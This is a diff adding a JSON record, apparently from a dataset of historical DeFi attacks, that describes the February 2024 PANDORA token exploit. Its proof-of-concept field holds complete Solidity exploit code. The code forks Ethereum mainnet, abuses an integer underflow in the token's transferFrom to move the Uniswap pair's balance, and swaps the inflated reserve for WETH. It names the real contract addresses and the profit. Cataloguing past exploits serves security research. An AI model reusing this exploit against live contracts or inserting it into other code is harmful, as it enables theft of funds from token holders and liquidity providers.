@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240201_pandora",
+  "slug": "pandora_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "PANDORA",
+  "attack_date": "2024-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "PANDORA - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// TX : https://app.blocksec.com/explorer/tx/eth/0x7c5a909b45014e35ddb89697f6be38d08eff30e7c3d3d553033a6efc3b444fdd\n// GUY : https://twitter.com/pennysplayer/status/1766479470058406174\n// Profit : ~17K USD\n// REASON : integer underflow\n\ninterface NoReturnTransferFrom {\n    function transfer(address to, uint256 amount) external returns (bool);\n    function approve(address spender, uint256 amount) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function transferFrom(address sender, address recipient, uint256 amount) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 constant WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    NoReturnTransferFrom constant PANDORA = NoReturnTransferFrom(0xddaDF1bf44363D07E750C20219C2347Ed7D826b9);\n    Uni_Pair_V2 V2_PAIR = Uni_Pair_V2(0x89CB997C36776D910Cfba8948Ce38613636CBc3c);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() external {\n        cheats.createSelectFork(\"mainnet\", 19_184_577);\n        // deal(address(WETH), address(this), 0);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker WETH before exploit\", WETH.balanceOf(address(this)), 18);\n        uint256 pandora_balance = PANDORA.balanceOf(address(V2_PAIR));\n        PANDORA.transferFrom(address(V2_PAIR), address(PANDORA), pandora_balance - 1);\n        V2_PAIR.sync();\n        (uint256 ethReserve, uint256 oldPANDORAReserve,) = V2_PAIR.getReserves();\n        PANDORA.transferFrom(address(PANDORA), address(V2_PAIR), pandora_balance - 1);\n        uint256 newPANDORAReserve = PANDORA.balanceOf(address(V2_PAIR));\n        uint256 amountin = newPANDORAReserve - oldPANDORAReserve;\n        uint256 swapAmount = amountin * 9975 * ethReserve / (oldPANDORAReserve * 10_000 + amountin * 9975);\n\n        //swap PANDORA to WBNB\n        V2_PAIR.swap(swapAmount, 0, address(this), \"\");\n        emit log_named_decimal_uint(\"[End] Attacker WETH after exploit\", WETH.balanceOf(address(this)), 18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-02/PANDORA_exp.sol",
+    "is_unlisted": true
+  }
+}
